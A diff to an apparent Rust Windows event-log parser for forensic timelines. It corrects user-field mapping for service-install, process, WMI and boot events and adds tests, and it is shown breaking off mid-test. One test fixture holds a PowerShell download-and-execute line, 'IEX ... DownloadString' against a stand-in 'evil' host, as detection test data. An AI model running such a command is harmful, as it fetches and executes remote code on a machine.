@@ -678,11 +678,11 @@ pub fn extract_event_value(parsed: &Value) -> Option<Event> {
         "evtx:7045" => {
             processname = f.get("ServiceName").cloned().unwrap_or_default();
             commandline = f.get("ImagePath").cloned();
-            subject_username = first_nonempty(&f, &["AccountName", "ServiceAccount"]).cloned().unwrap_or_default();
-            if subject_username.is_empty() {
-                subject_username = security_user.clone().unwrap_or_default();
-            }
-            target_username = f.get("StartType").cloned().unwrap_or_default();
+            // who installed it is the user of the record itself (`System/Security/@UserID`);
+            // the account the service runs as is `AccountName`. `StartType` is how the service
+            // is configured to start, not a user: it has no column in the timeline.
+            subject_username = security_user.clone().unwrap_or_default();
+            target_username = first_nonempty(&f, &["AccountName", "ServiceAccount"]).cloned().unwrap_or_default();
             parentprocessname = "services.exe".to_string();
         }
         "evtx:400" | "evtx:800" => {
@@ -722,7 +722,6 @@ pub fn extract_event_value(parsed: &Value) -> Option<Event> {
             commandline = f.get("CommandLine").cloned();
             parentprocessname = f.get("ParentImage").cloned().unwrap_or_default();
             subject_username = f.get("User").cloned().unwrap_or_default();
-            target_username = f.get("IntegrityLevel").cloned().unwrap_or_default();
             pid = f.get("ProcessId").map(|s| parse_pid(s)).unwrap_or(0);
             meta = Some(Box::new(ProcMeta {
                 ppid: f.get("ParentProcessId").map(|s| parse_pid(s)).unwrap_or(0),
@@ -765,7 +764,7 @@ pub fn extract_event_value(parsed: &Value) -> Option<Event> {
                 }
             }
             commandline = Some(details.trim().to_string());
-            subject_username = security_user.clone().unwrap_or_else(|| "SYSTEM".to_string());
+            subject_username = security_user.clone().unwrap_or_default();
             parentprocessname = "WmiPrvSE.exe".to_string();
         }
         "evtx:4689" => {
@@ -775,13 +774,11 @@ pub fn extract_event_value(parsed: &Value) -> Option<Event> {
             commandline = Some(format!("Process exited (status {})", f.get("Status").map(|s| s.as_str()).unwrap_or("?")));
         }
         "evtx:4608" => {
-            subject_username = "SYSTEM".to_string();
             processname = "Windows is starting up".to_string();
             commandline = Some("Boot: the Security audit subsystem started; every PID of the previous boot is gone".to_string());
             parentprocessname = "System".to_string();
         }
         "evtx:12" => {
-            subject_username = "SYSTEM".to_string();
             processname = "Operating system started".to_string();
             commandline = Some(match f.get("StartTime") {
                 Some(t) if !t.is_empty() => format!("Boot: kernel started at {} (Kernel-General)", t),
@@ -1394,9 +1391,25 @@ mod tests {
         let json = r##"{"Event":{"System":{"Provider":{"#attributes":{"Name":"Service Control Manager"}},"EventID":{"#attributes":{"Qualifiers":16384},"#text":7045},"TimeCreated":{"#attributes":{"SystemTime":"2016-09-21T03:41:02.542968Z"}},"Computer":"IE10Win7","Security":{"#attributes":{"UserID":"S-1-5-18"}}},"EventData":{"ServiceName":"KgXItsbKgTJzdzwl","ImagePath":"%SYSTEMROOT%\\duKhLYUX.exe","ServiceType":"user mode service","StartType":"demand start","AccountName":"LocalSystem"}}}"##;
         let e = extract_event(json).unwrap();
         assert_eq!(e.event_id, 7045);
-        assert_eq!(e.subject_username, "LocalSystem");
+        // the installer is the user of the record, the account the service runs as is the target
+        assert_eq!((e.subject_username.as_str(), e.target_username.as_str()), ("NT AUTHORITY\\SYSTEM", "LocalSystem"));
         assert_eq!(e.processname, "KgXItsbKgTJzdzwl");
         assert_eq!(e.commandline.as_deref(), Some("%SYSTEMROOT%\\duKhLYUX.exe"));
+    }
+
+    /// Rows no record names a user for have none: `SYSTEM` was a word of the parser.
+    #[test]
+    fn rows_without_user_evidence_have_no_user() {
+        for (provider, id) in [("Microsoft-Windows-Security-Auditing", 4608), ("Microsoft-Windows-Kernel-General", 12), ("Microsoft-Windows-WMI-Activity", 5861)] {
+            let json = format!(r##"{{"Event":{{{},"EventData":{{"CONSUMER":"x","PossibleCause":"y"}}}}}}"##, system(provider, id, ""));
+            let e = extract_event(&json).unwrap_or_else(|| panic!("{} {}", provider, id));
+            assert_eq!((e.subject_username.as_str(), e.target_username.as_str()), ("", ""), "{}", e.artifact);
+        }
+        // a 7045 without an account: the installer alone, and `StartType` nowhere
+        let json = format!(r##"{{"Event":{{{},"EventData":{{"ServiceName":"upd","ImagePath":"C:\\upd.exe","StartType":"auto start"}}}}}}"##, system("Service Control Manager", 7045, r##","Security":{"#attributes":{"UserID":"S-1-5-21-1-2-3-1104"}}"##));
+        let e = extract_event(&json).unwrap();
+        assert_eq!((e.subject_username.as_str(), e.target_username.as_str()), ("S-1-5-21-1-2-3-1104", ""));
+        assert!(!crate::timeline::event_csv(&e).contains("auto start"));
     }
 
     #[test]
@@ -1425,6 +1438,9 @@ mod tests {
         assert_eq!(e.processname, "C:\\Windows\\System32\\cmd.exe");
         assert_eq!(e.parentprocessname, "C:\\Windows\\explorer.exe");
         assert_eq!(e.subject_username, "LAB\\bob");
+        // the integrity level is not a user: it is kept for the hunt, not in a user column
+        assert_eq!(e.target_username, "");
+        assert_eq!(e.meta.as_ref().unwrap().integrity, "Medium");
 
         let ps = format!(
             r##"{{"Event":{{{},"EventData":{{"MessageNumber":1,"MessageTotal":1,"ScriptBlockText":"IEX (New-Object Net.WebClient).DownloadString('http://evil/a')","ScriptBlockId":"abc","Path":""}}}}}}"##,
